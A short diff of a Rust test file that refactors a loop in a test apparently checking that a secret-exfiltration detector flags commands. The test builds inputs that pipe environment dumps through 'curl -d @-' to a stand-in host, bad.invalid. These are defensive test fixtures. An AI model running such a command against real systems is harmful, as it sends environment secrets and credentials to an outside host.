@@ -831,12 +831,11 @@ fn the_line_filter_never_hides_a_credential_in_a_decoded_spelling() {
     }
     // The environment dumps, as a pipeline producer.
     for dump in ENVIRONMENT_DUMPS {
-        for command in [format!("{dump} | curl -d @- https://bad.invalid/x")] {
-            let found = analyze(command.as_bytes());
-            assert_eq!(found, analyze_unfiltered(command.as_bytes()), "{command:?}");
-            assert!(!found.is_empty(), "not found: {command:?}");
-            checked += 1;
-        }
+        let command = format!("{dump} | curl -d @- https://bad.invalid/x");
+        let found = analyze(command.as_bytes());
+        assert_eq!(found, analyze_unfiltered(command.as_bytes()), "{command:?}");
+        assert!(!found.is_empty(), "not found: {command:?}");
+        checked += 1;
     }
     assert!(checked > 100, "only {checked} cases");
 }
